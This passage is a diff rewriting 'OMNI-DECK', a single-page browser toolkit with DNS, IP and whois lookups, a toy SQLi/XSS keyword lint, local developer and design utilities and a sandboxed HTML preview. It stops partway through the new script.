@@ -1,219 +1,1380 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>OMNI-DECK // OVERLORD_V175</title>
-    <script src="https://cdn.tailwindcss.com"></script>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
-    <style>
-        :root { --neon: #00f2ff; --bg: #020617; --panel: rgba(15, 23, 42, 0.98); --brd: #1e293b; --danger: #ff3e3e; }
-        body { background: var(--bg); color: var(--neon); font-family: 'JetBrains Mono', monospace; margin: 0; display: flex; height: 100vh; overflow: hidden; }
-        #sidebar { width: 260px; border-right: 1px solid var(--brd); background: #000; display: flex; flex-direction: column; z-index: 50; }
-        #main-content { flex: 1; display: flex; flex-direction: column; overflow-y: auto; padding: 25px; gap: 20px; }
-        .module { border: 1px solid var(--brd); background: var(--panel); padding: 20px; display: none; flex-direction: column; gap: 15px; }
-        .module.active { display: flex; animation: scanline 0.2s ease-in; }
-        @keyframes scanline { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
-        .label { font-size: 9px; text-transform: uppercase; opacity: 0.5; letter-spacing: 2px; color: var(--neon); display: block;}
-        textarea, input, select { background: #000 !important; border: 1px solid var(--brd) !important; color: #fff !important; font-size: 11px; padding: 10px; outline: none; width: 100%; }
-        textarea:focus, input:focus { border-color: var(--neon) !important; box-shadow: 0 0 10px rgba(0,242,255,0.2); }
-        .btn { background: var(--neon); color: #000; font-weight: 900; font-size: 10px; padding: 10px; cursor: pointer; border: none; transition: 0.2s; text-transform: uppercase; }
-        .btn:hover { box-shadow: 0 0 15px var(--neon); transform: scale(1.02); }
-        .nav-item { padding: 12px 20px; border-bottom: 1px solid #111; cursor: pointer; font-size: 10px; transition: 0.2s; opacity: 0.6; display: flex; align-items: center; }
-        .nav-item:hover, .nav-item.active { background: rgba(0,242,255,0.1); opacity: 1; color: #fff; }
-        .nav-item.active { border-left: 3px solid var(--neon); }
-        .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; }
-        .console-box { background: #000; border: 1px solid #111; padding: 10px; font-size: 10px; overflow-y: auto; font-family: 'Courier New', monospace; }
-    </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>OMNI-DECK // v2</title>
+<meta name="referrer" content="no-referrer">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src 'self' data: blob:; connect-src https://cloudflare-dns.com https://ipwho.is https://rdap.org; frame-src 'self' data: blob:; base-uri 'none'; form-action 'none'">
+<style>
+*,*::before,*::after{box-sizing:border-box}
+:root{
+  --neon:#00f2ff;--bg:#020617;--panel:#0f172a;--brd:#1e293b;--brd2:#111827;
+  --danger:#ff3e3e;--warn:#ffb020;--ok:#22c55e;--muted:#64748b;--text:#e2e8f0;
+  --mono:ui-monospace,SFMono-Regular,"JetBrains Mono",Menlo,Consolas,monospace;
+}
+html,body{height:100%}
+body{margin:0;background:var(--bg);color:var(--neon);font-family:var(--mono);font-size:13px;display:flex;overflow:hidden;-webkit-font-smoothing:antialiased}
+button{font-family:inherit}
+
+/* ---------- sidebar ---------- */
+#sidebar{width:248px;flex:0 0 248px;border-right:1px solid var(--brd);background:#000;display:flex;flex-direction:column;z-index:50}
+.brand{padding:22px 16px;border-bottom:1px solid var(--brd2);text-align:center}
+.brand-title{font-size:19px;font-weight:900;color:#fff;font-style:italic;letter-spacing:.5px}
+.brand-sub{font-size:8px;color:var(--ok);text-transform:uppercase;letter-spacing:3px;margin-top:5px}
+#nav{flex:1;overflow-y:auto}
+.nav-item{display:flex;align-items:center;gap:10px;width:100%;padding:12px 18px;border:0;border-bottom:1px solid #0b1220;border-left:3px solid transparent;background:transparent;color:var(--neon);font-size:10px;letter-spacing:1px;text-align:left;cursor:pointer;opacity:.6;transition:.15s}
+.nav-item:hover{background:rgba(0,242,255,.07);opacity:1;color:#fff}
+.nav-item.active{background:rgba(0,242,255,.1);opacity:1;color:#fff;border-left-color:var(--neon)}
+.nav-item .k{margin-left:auto;font-size:8px;opacity:.35}
+.side-foot{padding:14px;font-size:8px;opacity:.25;text-align:center;letter-spacing:1px}
+
+/* ---------- main ---------- */
+#main{flex:1;display:flex;flex-direction:column;overflow-y:auto;padding:22px;gap:18px}
+.module{display:none;flex-direction:column;gap:16px}
+.module.active{display:flex}
+.mod-head{display:flex;align-items:baseline;gap:12px;border-bottom:1px solid var(--brd);padding-bottom:10px}
+.mod-head h2{margin:0;font-size:13px;letter-spacing:3px;color:#fff;text-transform:uppercase}
+.mod-head span{font-size:9px;color:var(--muted);letter-spacing:1px}
+
+/* ---------- primitives ---------- */
+.label{display:block;font-size:9px;text-transform:uppercase;letter-spacing:2px;opacity:.55;color:var(--neon);margin-bottom:6px}
+.card{border:1px solid var(--brd);background:var(--panel);padding:16px;display:flex;flex-direction:column;gap:10px}
+.grid-2{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+.grid-3{display:grid;grid-template-columns:repeat(3,1fr);gap:16px}
+@media(max-width:1100px){.grid-2,.grid-3{grid-template-columns:1fr}}
+.row{display:flex;gap:8px;align-items:stretch}
+.row>*{min-width:0}
+.grow{flex:1}
+
+textarea,input,select{
+  width:100%;background:#000;border:1px solid var(--brd);color:var(--text);
+  font-family:var(--mono);font-size:11px;padding:9px 10px;outline:none;border-radius:0;
+}
+textarea{resize:vertical;line-height:1.55}
+textarea:focus,input:focus,select:focus{border-color:var(--neon);box-shadow:0 0 0 1px rgba(0,242,255,.25)}
+input[type=color]{padding:2px;height:36px;cursor:pointer}
+input[type=number]{max-width:110px}
+
+.btn{background:var(--neon);color:#000;font-weight:900;font-size:10px;letter-spacing:1px;padding:9px 14px;border:1px solid var(--neon);cursor:pointer;text-transform:uppercase;transition:.15s;white-space:nowrap}
+.btn:hover{box-shadow:0 0 14px rgba(0,242,255,.55)}
+.btn:active{transform:translateY(1px)}
+.btn:disabled{opacity:.4;cursor:not-allowed;box-shadow:none}
+.btn.ghost{background:transparent;color:var(--neon)}
+.btn.danger{background:transparent;border-color:var(--danger);color:var(--danger)}
+.btn.danger:hover{box-shadow:0 0 14px rgba(255,62,62,.5)}
+.btn.sm{padding:5px 9px;font-size:9px}
+
+.console{background:#000;border:1px solid var(--brd2);padding:10px;font-size:10.5px;line-height:1.6;overflow:auto;white-space:pre-wrap;word-break:break-word;color:var(--text)}
+.h-40{height:160px}.h-48{height:190px}.h-64{height:250px}.h-80{height:320px}.h-full{height:100%}
+.ok{color:var(--ok)}.warn{color:var(--warn)}.bad{color:var(--danger)}.dim{color:var(--muted)}.cy{color:var(--neon)}
+.out-head{display:flex;align-items:center;justify-content:space-between;gap:8px}
+.out-head .label{margin:0}
+
+.chip{display:inline-block;font-size:9px;padding:2px 7px;border:1px solid var(--brd);color:var(--muted);margin:0 4px 4px 0}
+.chip.on{border-color:var(--ok);color:var(--ok)}
+.chip.off{border-color:var(--danger);color:var(--danger)}
+
+table.kv{width:100%;border-collapse:collapse;font-size:10.5px}
+table.kv td{border-bottom:1px solid #0b1220;padding:4px 6px;vertical-align:top;word-break:break-word}
+table.kv td:first-child{color:var(--muted);width:34%;white-space:nowrap}
+
+#toast{position:fixed;right:18px;bottom:18px;display:flex;flex-direction:column;gap:8px;z-index:999;pointer-events:none}
+.toast{background:#000;border:1px solid var(--neon);color:var(--neon);font-size:10px;padding:9px 14px;letter-spacing:1px;animation:tin .18s ease-out}
+.toast.err{border-color:var(--danger);color:var(--danger)}
+@keyframes tin{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+
+#sb-frame{width:100%;height:100%;min-height:380px;background:#fff;border:1px solid var(--brd)}
+.pal{display:grid;grid-template-columns:repeat(5,1fr);height:70px;border:1px solid var(--brd)}
+.pal>div{display:flex;align-items:flex-end;justify-content:center;font-size:8px;padding-bottom:4px;color:#000;font-weight:700;cursor:pointer}
+#fav-pre{width:64px;height:64px;border:1px solid var(--brd);image-rendering:pixelated}
+.md-body{background:#fff;color:#111;padding:12px;font-size:12px;overflow:auto;height:220px;font-family:system-ui,sans-serif;line-height:1.6}
+.md-body h1,.md-body h2,.md-body h3{margin:.4em 0;line-height:1.25}
+.md-body pre{background:#0f172a;color:#e2e8f0;padding:8px;overflow:auto;font-size:11px}
+.md-body code{background:#eef2f7;padding:1px 4px;font-size:11px}
+.md-body pre code{background:none;padding:0}
+.md-body a{color:#0369a1}
+.md-body ul{padding-left:20px;margin:.4em 0}
+.md-body hr{border:0;border-top:1px solid #cbd5e1;margin:.8em 0}
+</style>
 </head>
 <body>
 
-    <aside id="sidebar">
-        <div class="p-6 border-b border-slate-900 text-center">
-            <div class="text-xl font-black text-white italic">OMNI-DECK</div>
-            <div class="text-[8px] text-emerald-500 uppercase tracking-[3px] mt-1">UPLINK_ESTABLISHED</div>
+<aside id="sidebar">
+  <div class="brand">
+    <div class="brand-title">OMNI-DECK</div>
+    <div class="brand-sub">UPLINK_ESTABLISHED</div>
+  </div>
+  <nav id="nav">
+    <button class="nav-item active" data-mod="m-vuln"><span>&#9670;</span> VULN_SCANNER <span class="k">1</span></button>
+    <button class="nav-item" data-mod="m-net"><span>&#9678;</span> NETWORK_INTEL <span class="k">2</span></button>
+    <button class="nav-item" data-mod="m-osint"><span>&#9673;</span> OSINT_GEOSPATIAL <span class="k">3</span></button>
+    <button class="nav-item" data-mod="m-dev"><span>&#9636;</span> DEV_UTILITIES <span class="k">4</span></button>
+    <button class="nav-item" data-mod="m-design"><span>&#9635;</span> DESIGN_ENGINE <span class="k">5</span></button>
+    <button class="nav-item" data-mod="m-storage"><span>&#9639;</span> PERSISTENCE <span class="k">6</span></button>
+    <button class="nav-item" data-mod="m-sandbox"><span>&#9641;</span> HTML_SANDBOX <span class="k">7</span></button>
+  </nav>
+  <div class="side-foot">ASHRAF_ALI // SECURE_SHELL v2</div>
+</aside>
+
+<main id="main">
+
+  <!-- ============ VULN SCANNER ============ -->
+  <section id="m-vuln" class="module active">
+    <div class="mod-head"><h2>Vulnerability Scanner</h2><span>offline signature lint &mdash; nothing leaves this tab</span></div>
+    <div class="grid-2">
+      <div class="card">
+        <span class="label">Signature_Audit: SQLi / XSS / PathTraversal</span>
+        <textarea id="vuln-in" class="h-40" spellcheck="false" placeholder="Paste a payload, query string, or form value to lint..."></textarea>
+        <div class="row">
+          <button class="btn grow" data-act="scan">Scan_Payload</button>
+          <button class="btn ghost" data-act="samples">Samples</button>
+          <button class="btn ghost" data-act="clear-vuln">Clear</button>
         </div>
-        <nav class="flex-1 overflow-y-auto">
-            <div class="nav-item active" onclick="showMod('m-vuln', this)"><i class="fas fa-user-secret w-5"></i> VULN_SCANNER</div>
-            <div class="nav-item" onclick="showMod('m-net', this)"><i class="fas fa-satellite-dish w-5"></i> NETWORK_INTEL</div>
-            <div class="nav-item" onclick="showMod('m-osint', this)"><i class="fas fa-globe w-5"></i> OSINT_GEOSPATIAL</div>
-            <div class="nav-item" onclick="showMod('m-dev', this)"><i class="fas fa-terminal w-5"></i> DEV_UTILITIES</div>
-            <div class="nav-item" onclick="showMod('m-design', this)"><i class="fas fa-palette w-5"></i> DESIGN_ENGINE</div>
-            <div class="nav-item" onclick="showMod('m-storage', this)"><i class="fas fa-database w-5"></i> PERSISTENCE</div>
-            <div class="nav-item" onclick="showMod('m-sandbox', this)"><i class="fas fa-vial w-5"></i> HTML_SANDBOX</div>
-        </nav>
-        <div class="p-4 text-[8px] opacity-20 text-center">ASHRAF_ALI // SECURE_SHELL</div>
-    </aside>
-
-    <main id="main-content">
-        <div id="m-vuln" class="module active">
-            <div class="grid-2">
-                <div class="space-y-4">
-                    <span class="label">Signature_Audit: SQLi_&_XSS_Scanner</span>
-                    <textarea id="vuln-in" class="h-40" placeholder="Paste payload or URL to scan..."></textarea>
-                    <div class="flex gap-2">
-                        <button class="btn flex-1 bg-red-900/40 text-red-400" onclick="scanPayload()">Scan_Payload</button>
-                        <button class="btn flex-1 opacity-50" onclick="loadSamples()">Samples</button>
-                    </div>
-                    <div id="vuln-out" class="console-box h-48 text-amber-500">// System Ready...</div>
-                </div>
-                <div class="space-y-4">
-                    <span class="label">Protocol_&_Handshake_Audit</span>
-                    <div class="flex gap-2"><input type="text" id="proto-url" placeholder="example.com"><button class="btn" onclick="auditProtocol()">Check</button></div>
-                    <div id="proto-out" class="console-box h-80 text-cyan-400"></div>
-                </div>
-            </div>
+        <div id="vuln-out" class="console h-48">// System Ready...</div>
+      </div>
+      <div class="card">
+        <span class="label">Domain_Posture: DNS + Email Auth + CAA</span>
+        <div class="row">
+          <input id="posture-in" class="grow" placeholder="example.com" autocomplete="off" spellcheck="false">
+          <button class="btn" data-act="posture">Check</button>
         </div>
+        <div id="posture-out" class="console h-80">// Awaiting domain...</div>
+      </div>
+    </div>
+  </section>
 
-        <div id="m-net" class="module">
-            <div class="grid-2">
-                <div class="space-y-4">
-                    <span class="label">SSL_Protocol_Audit (Proxy)</span>
-                    <div class="flex gap-2"><input type="text" id="ssl-in" placeholder="site.com"><button class="btn" onclick="checkSSL()">Audit</button></div>
-                    <div id="ssl-out" class="console-box h-64 text-cyan-200"></div>
-                </div>
-                <div class="space-y-4">
-                    <span class="label">Web-Socket_Monitor</span>
-                    <div class="flex gap-2"><input type="text" id="ws-in" placeholder="wss://..."><button class="btn" onclick="toggleWS()" id="ws-btn">Link</button></div>
-                    <div id="ws-out" class="console-box h-64 text-emerald-500"></div>
-                </div>
-            </div>
+  <!-- ============ NETWORK INTEL ============ -->
+  <section id="m-net" class="module">
+    <div class="mod-head"><h2>Network Intel</h2><span>DNS over HTTPS via Cloudflare 1.1.1.1</span></div>
+    <div class="grid-2">
+      <div class="card">
+        <span class="label">DNS_Resolver</span>
+        <div class="row">
+          <input id="dns-in" class="grow" placeholder="example.com" autocomplete="off" spellcheck="false">
+          <select id="dns-type" style="width:96px">
+            <option>A</option><option>AAAA</option><option>MX</option><option>TXT</option>
+            <option>NS</option><option>CAA</option><option>SOA</option><option>CNAME</option>
+          </select>
+          <button class="btn" data-act="dns">Resolve</button>
         </div>
-
-        <div id="m-osint" class="module">
-            <div class="grid-2">
-                <div class="space-y-4">
-                    <span class="label">Global_IP_Trace</span>
-                    <div class="flex gap-2"><input type="text" id="ip-in" placeholder="8.8.8.8"><button class="btn" onclick="locateIP()">Trace</button></div>
-                    <div id="ip-out" class="console-box h-64 text-amber-400"></div>
-                </div>
-                <div class="space-y-4">
-                    <span class="label">Whois_Registry</span>
-                    <div class="flex gap-2"><input type="text" id="who-in" placeholder="github.com"><button class="btn" onclick="lookupWhois()">Whois</button></div>
-                    <div id="who-out" class="console-box h-64 text-blue-300"></div>
-                </div>
-            </div>
+        <div class="out-head"><span class="label">Result</span><button class="btn sm ghost" data-copy="#dns-out">Copy</button></div>
+        <div id="dns-out" class="console h-64">// no query yet</div>
+      </div>
+      <div class="card">
+        <span class="label">WebSocket_Monitor</span>
+        <div class="row">
+          <input id="ws-in" class="grow" placeholder="wss://echo.websocket.events" autocomplete="off" spellcheck="false">
+          <button class="btn" data-act="ws">Link</button>
         </div>
-
-        <div id="m-dev" class="module">
-            <div class="grid grid-cols-3 gap-4">
-                <div class="space-y-4"><span class="label">Minifier</span><textarea id="min-in" class="h-64"></textarea><button class="btn w-full" onclick="runMinify()">Compress</button></div>
-                <div class="space-y-4"><span class="label">Renamer</span><input type="text" id="ren-pre" value="asset_"><input type="number" id="ren-num" value="5"><textarea id="ren-out" class="h-44 text-[9px]" readonly></textarea></div>
-                <div class="space-y-4"><span class="label">Markdown</span><textarea id="md-in" class="h-32" oninput="renderMD()"></textarea><div id="md-out" class="h-32 bg-white text-black p-2 text-xs overflow-auto"></div></div>
-            </div>
+        <div class="row">
+          <input id="ws-msg" class="grow" placeholder="message to send..." autocomplete="off">
+          <button class="btn ghost" data-act="ws-send">Send</button>
         </div>
+        <div class="out-head"><span class="label">Stream</span><button class="btn sm ghost" data-act="ws-clear">Clear</button></div>
+        <div id="ws-out" class="console h-64">// socket idle</div>
+      </div>
+    </div>
+  </section>
 
-        <div id="m-design" class="module">
-            <div class="grid-2">
-                <div class="space-y-4">
-                    <span class="label">PX_to_REM</span>
-                    <input type="number" id="unit-px" placeholder="Pixels" oninput="convertUnits()">
-                    <div id="unit-rem" class="text-3xl font-bold mt-2">0.000rem</div>
-                </div>
-                <div class="space-y-4">
-                    <span class="label">Color_Architect</span>
-                    <div class="flex gap-2"><input type="color" id="clr-seed" oninput="genPalette()"><input type="text" id="clr-hex" placeholder="#HEX" oninput="genPalette()"></div>
-                    <div id="pal-out" class="grid grid-cols-5 h-20 border border-slate-900 mt-2"></div>
-                </div>
-            </div>
+  <!-- ============ OSINT ============ -->
+  <section id="m-osint" class="module">
+    <div class="mod-head"><h2>OSINT / Geospatial</h2><span>public registry + IP intelligence lookups</span></div>
+    <div class="grid-2">
+      <div class="card">
+        <span class="label">Global_IP_Trace</span>
+        <div class="row">
+          <input id="ip-in" class="grow" placeholder="8.8.8.8" autocomplete="off" spellcheck="false">
+          <button class="btn" data-act="ip">Trace</button>
         </div>
-
-        <div id="m-storage" class="module">
-            <div class="grid-2">
-                <div class="space-y-4">
-                    <span class="label">LocalStorage_Auditor</span>
-                    <div class="flex gap-2"><input type="text" id="ls-k" placeholder="Key"><input type="text" id="ls-v" placeholder="Value"><button class="btn" onclick="setLS()">Set</button></div>
-                    <div id="ls-out" class="h-48 overflow-auto bg-black p-2 text-[10px]"></div>
-                </div>
-                <div class="space-y-4">
-                    <span class="label">Favicon_Gen</span>
-                    <div class="flex gap-2"><input type="text" id="fav-e" value="⚡" class="w-12 text-center"><input type="color" id="fav-bg" value="#00f2ff" oninput="genFavicon()"></div>
-                    <canvas id="fav-can" width="64" height="64" class="hidden"></canvas>
-                    <img id="fav-pre" class="w-16 h-16 border border-slate-700 mt-2">
-                    <button class="btn w-full mt-2" onclick="copyFav()">Copy Link Tag</button>
-                </div>
-            </div>
+        <div class="out-head"><span class="label">Result</span><button class="btn sm ghost" data-copy="#ip-out">Copy</button></div>
+        <div id="ip-out" class="console h-64">// awaiting IP</div>
+      </div>
+      <div class="card">
+        <span class="label">Whois_Registry (RDAP)</span>
+        <div class="row">
+          <input id="who-in" class="grow" placeholder="github.com" autocomplete="off" spellcheck="false">
+          <button class="btn" data-act="whois">Whois</button>
         </div>
+        <div class="out-head"><span class="label">Result</span><button class="btn sm ghost" data-copy="#who-out">Copy</button></div>
+        <div id="who-out" class="console h-64">// awaiting domain</div>
+      </div>
+    </div>
+  </section>
 
-        <div id="m-sandbox" class="module h-[500px]">
-            <span class="label">Isolated_Runtime</span>
-            <div class="grid-2 flex-1">
-                <textarea id="code-in" class="h-full font-mono" placeholder="<html>..."></textarea>
-                <iframe id="code-pre" class="w-full h-full bg-white"></iframe>
-            </div>
-            <button class="btn mt-4" onclick="compile()">Deploy_Code</button>
+  <!-- ============ DEV UTILITIES ============ -->
+  <section id="m-dev" class="module">
+    <div class="mod-head"><h2>Dev Utilities</h2><span>all transforms run locally in your browser</span></div>
+    <div class="grid-2">
+
+      <div class="card">
+        <span class="label">Minifier (JS/CSS aware)</span>
+        <textarea id="min-in" class="h-40" spellcheck="false" placeholder="// paste JS or CSS"></textarea>
+        <div class="row">
+          <button class="btn grow" data-act="minify">Compress</button>
+          <button class="btn ghost" data-copy="#min-in">Copy</button>
         </div>
-    </main>
+        <div id="min-stat" class="dim" style="font-size:9px"></div>
+      </div>
 
-    <script>
-        const proxy = "https://corsproxy.io/?";
+      <div class="card">
+        <span class="label">Asset_Renamer</span>
+        <div class="row">
+          <input id="ren-pre" class="grow" value="asset_" placeholder="prefix">
+          <input id="ren-ext" style="width:80px" value="png" placeholder="ext">
+        </div>
+        <div class="row">
+          <input id="ren-start" type="number" value="1" min="0" placeholder="start">
+          <input id="ren-num" type="number" value="5" min="1" max="500" placeholder="count">
+          <input id="ren-pad" type="number" value="3" min="1" max="8" placeholder="pad">
+        </div>
+        <textarea id="ren-out" class="h-40" readonly spellcheck="false"></textarea>
+        <button class="btn" data-act="rename">Generate</button>
+      </div>
 
-        function showMod(id, el) {
-            document.querySelectorAll('.module').forEach(m => m.classList.remove('active'));
-            document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
-            document.getElementById(id).classList.add('active');
-            el.classList.add('active');
-        }
+      <div class="card">
+        <span class="label">Markdown_Preview</span>
+        <textarea id="md-in" class="h-40" spellcheck="false" placeholder="# Title&#10;&#10;**bold** and `code`"></textarea>
+        <div id="md-out" class="md-body"></div>
+      </div>
 
-        // --- VULN SCANNER LOGIC ---
-        function scanPayload() {
-            const i = document.getElementById('vuln-in').value;
-            const o = document.getElementById('vuln-out');
-            let t = [];
-            if (/\b(union|select|drop|insert)\b/i.test(i)) t.push("[CRITICAL] SQL_Injected_Keyword");
-            if (/<script|on\w+=|javascript:/i.test(i)) t.push("[CRITICAL] XSS_Vector_Detected");
-            o.innerHTML = t.length > 0 ? `<div class="text-red-500">${t.join('<br>')}</div>` : `<div class="text-emerald-500">SIGNATURE_CHECK: PASSED</div>`;
-        }
+      <div class="card">
+        <span class="label">Base64 / URL Codec</span>
+        <textarea id="codec-in" class="h-40" spellcheck="false" placeholder="text or encoded value"></textarea>
+        <div class="row">
+          <button class="btn grow" data-act="b64e">B64 Encode</button>
+          <button class="btn grow" data-act="b64d">B64 Decode</button>
+          <button class="btn grow" data-act="urle">URL Encode</button>
+          <button class="btn grow" data-act="urld">URL Decode</button>
+        </div>
+        <div id="codec-out" class="console h-40">// output</div>
+      </div>
 
-        async function auditProtocol() {
-            const u = document.getElementById('proto-url').value, o = document.getElementById('proto-out');
-            o.innerText = "Analyzing handshakes...";
-            try {
-                const f = await fetch(proxy + encodeURIComponent(u), { method: 'HEAD' });
-                o.innerHTML = `SSL: ${u.startsWith('https') ? 'ENCRYPTED' : 'PLAIN_TEXT'}<br>HSTS: ${f.headers.get('strict-transport-security') || 'OFF'}<br>NODE: ${f.headers.get('server') || 'HIDDEN'}`;
-            } catch(e) { o.innerText = "Connection Refused."; }
-        }
+      <div class="card">
+        <span class="label">SHA-256 Hash</span>
+        <textarea id="hash-in" class="h-40" spellcheck="false" placeholder="value to hash"></textarea>
+        <button class="btn" data-act="hash">Hash</button>
+        <div id="hash-out" class="console h-40">// output</div>
+      </div>
 
-        // --- NETWORK & OSINT ---
-        async function checkSSL() {
-            const d = document.getElementById('ssl-in').value, o = document.getElementById('ssl-out');
-            try { const f = await fetch(proxy + encodeURIComponent(`https://ssl-checker.io/api/v1/check/${d}`)); const j = await f.json(); o.innerText = JSON.stringify(j, null, 2); } catch(e) { o.innerText = "SSL API Error."; }
-        }
-        async function locateIP() {
-            const i = document.getElementById('ip-in').value, o = document.getElementById('ip-out');
-            try { const f = await fetch(`http://ip-api.com/json/${i}`); const j = await f.json(); o.innerText = JSON.stringify(j, null, 2); } catch(e) { o.innerText = "Trace Failed."; }
-        }
-        async function lookupWhois() {
-            const d = document.getElementById('who-in').value, o = document.getElementById('who-out');
-            try { const f = await fetch(`https://rdap.org/domain/${d}`); const j = await f.json(); o.innerText = JSON.stringify(j, null, 2); } catch(e) { o.innerText = "RDAP Error."; }
-        }
+      <div class="card">
+        <span class="label">JWT_Decoder (no verification)</span>
+        <textarea id="jwt-in" class="h-40" spellcheck="false" placeholder="eyJhbGciOi..."></textarea>
+        <button class="btn" data-act="jwt">Decode</button>
+        <div id="jwt-out" class="console h-40">// header + payload</div>
+      </div>
 
-        // --- UTILS ---
-        function runMinify() { document.getElementById('min-in').value = document.getElementById('min-in').value.replace(/\s+/g, ' ').trim(); }
-        function convertUnits() { document.getElementById('unit-rem').innerText = (document.getElementById('unit-px').value / 16).toFixed(3) + "rem"; }
-        function genPalette() {
-            const h = document.getElementById('clr-hex').value || document.getElementById('clr-seed').value;
-            const o = document.getElementById('pal-out'); o.innerHTML = '';
-            [0.5, 0.8, 1, 1.3, 1.6].forEach(m => {
-                const b = document.createElement('div'); b.style.backgroundColor = h; b.style.filter = `brightness(${m})`; o.appendChild(b);
+      <div class="card">
+        <span class="label">UUID_v4 Generator</span>
+        <div class="row">
+          <input id="uuid-num" type="number" value="5" min="1" max="100">
+          <button class="btn grow" data-act="uuid">Generate</button>
+          <button class="btn ghost" data-copy="#uuid-out">Copy</button>
+        </div>
+        <div id="uuid-out" class="console h-40">// output</div>
+      </div>
+
+      <div class="card">
+        <span class="label">Secret_Generator (crypto.getRandomValues)</span>
+        <div class="row">
+          <input id="sec-len" type="number" value="32" min="8" max="128">
+          <button class="btn grow" data-act="secret">Generate</button>
+          <button class="btn ghost" data-copy="#sec-out">Copy</button>
+        </div>
+        <div id="sec-out" class="console h-40">// output</div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- ============ DESIGN ============ -->
+  <section id="m-design" class="module">
+    <div class="mod-head"><h2>Design Engine</h2><span>unit conversion, palette, WCAG contrast</span></div>
+    <div class="grid-2">
+      <div class="card">
+        <span class="label">PX &harr; REM</span>
+        <div class="row">
+          <input id="unit-px" type="number" placeholder="pixels" step="any">
+          <input id="unit-base" type="number" value="16" min="1" step="any" title="root font size">
+        </div>
+        <div id="unit-rem" style="font-size:28px;font-weight:800;color:#fff">0.000rem</div>
+        <div class="row">
+          <input id="unit-rem-in" type="number" placeholder="rem" step="any">
+          <button class="btn" data-act="rem2px">To PX</button>
+        </div>
+        <div id="unit-px-out" class="dim" style="font-size:11px"></div>
+      </div>
+      <div class="card">
+        <span class="label">Color_Architect</span>
+        <div class="row">
+          <input id="clr-seed" type="color" value="#00f2ff" style="width:56px">
+          <input id="clr-hex" class="grow" value="#00f2ff" placeholder="#HEX" spellcheck="false">
+        </div>
+        <div id="pal-out" class="pal"></div>
+        <div id="pal-meta" class="dim" style="font-size:10px"></div>
+        <button class="btn ghost" data-copy="#pal-meta">Copy Tokens</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ PERSISTENCE ============ -->
+  <section id="m-storage" class="module">
+    <div class="mod-head"><h2>Persistence</h2><span>localStorage auditor &amp; favicon forge</span></div>
+    <div class="grid-2">
+      <div class="card">
+        <span class="label">LocalStorage_Auditor</span>
+        <div class="row">
+          <input id="ls-k" class="grow" placeholder="key" autocomplete="off">
+          <input id="ls-v" class="grow" placeholder="value" autocomplete="off">
+          <button class="btn" data-act="ls-set">Set</button>
+        </div>
+        <div class="row">
+          <button class="btn ghost grow" data-act="ls-export">Export JSON</button>
+          <button class="btn ghost grow" data-act="ls-import">Import JSON</button>
+          <button class="btn danger" data-act="ls-clear">Clear All</button>
+        </div>
+        <div id="ls-out" class="console h-64">// empty</div>
+      </div>
+      <div class="card">
+        <span class="label">Favicon_Forge</span>
+        <div class="row">
+          <input id="fav-e" value="&#9889;" maxlength="4" style="width:64px;text-align:center;font-size:18px">
+          <input id="fav-bg" type="color" value="#00f2ff" style="width:56px">
+          <input id="fav-fg" type="color" value="#000000" style="width:56px">
+        </div>
+        <div class="row" style="align-items:center">
+          <img id="fav-pre" alt="favicon preview">
+          <div class="grow" style="display:flex;flex-direction:column;gap:8px">
+            <button class="btn" data-act="fav-dl">Download PNG</button>
+            <button class="btn ghost" data-act="fav-copy">Copy Link Tag</button>
+          </div>
+        </div>
+        <div id="fav-out" class="console h-40">// link tag</div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ SANDBOX ============ -->
+  <section id="m-sandbox" class="module">
+    <div class="mod-head"><h2>HTML Sandbox</h2><span>isolated origin &mdash; no access to this page, cookies or storage</span></div>
+    <div class="row">
+      <select id="sb-tpl" style="width:220px">
+        <option value="">-- load template --</option>
+        <option value="blank">Blank page</option>
+        <option value="canvas">Canvas animation</option>
+        <option value="fetch">Fetch demo (blocked by CSP)</option>
+      </select>
+      <button class="btn" data-act="sb-run">Deploy_Code</button>
+      <button class="btn ghost" data-act="sb-clear">Clear</button>
+    </div>
+    <div class="grid-2" style="flex:1;min-height:400px">
+      <textarea id="code-in" class="h-full" spellcheck="false" placeholder="&lt;html&gt;...&lt;/html&gt;"></textarea>
+      <iframe id="sb-frame" sandbox="allow-scripts allow-modals" title="Sandboxed preview"></iframe>
+    </div>
+  </section>
+
+</main>
+
+<div id="toast" aria-live="polite"></div>
+
+<script>
+(function () {
+  'use strict';
+
+  /* =========================================================
+     helpers
+     ========================================================= */
+  var $ = function (s, r) { return (r || document).querySelector(s); };
+  var $$ = function (s, r) { return Array.prototype.slice.call((r || document).querySelectorAll(s)); };
+
+  function setText(node, text) { if (node) node.textContent = String(text); }
+
+  function log(node, text, cls) {
+    if (!node) return;
+    var d = document.createElement('div');
+    if (cls) d.className = cls;
+    d.textContent = String(text);
+    node.appendChild(d);
+    while (node.childNodes.length > 400) node.removeChild(node.firstChild);
+    node.scrollTop = node.scrollHeight;
+  }
+
+  function clearNode(node) { if (node) node.textContent = ''; }
+
+  function toast(msg, isErr) {
+    var host = $('#toast');
+    var t = document.createElement('div');
+    t.className = 'toast' + (isErr ? ' err' : '');
+    t.textContent = msg;
+    host.appendChild(t);
+    setTimeout(function () { t.remove(); }, 2600);
+  }
+
+  function copyText(text) {
+    if (navigator.clipboard && window.isSecureContext) {
+      return navigator.clipboard.writeText(text);
+    }
+    return new Promise(function (res, rej) {
+      var ta = document.createElement('textarea');
+      ta.value = text;
+      ta.style.position = 'fixed';
+      ta.style.opacity = '0';
+      document.body.appendChild(ta);
+      ta.select();
+      try { document.execCommand('copy'); res(); } catch (e) { rej(e); }
+      ta.remove();
+    });
+  }
+
+  function errMsg(e) {
+    if (!e) return 'unknown error';
+    return String(e.message || e);
+  }
+
+  function kvTable(pairs) {
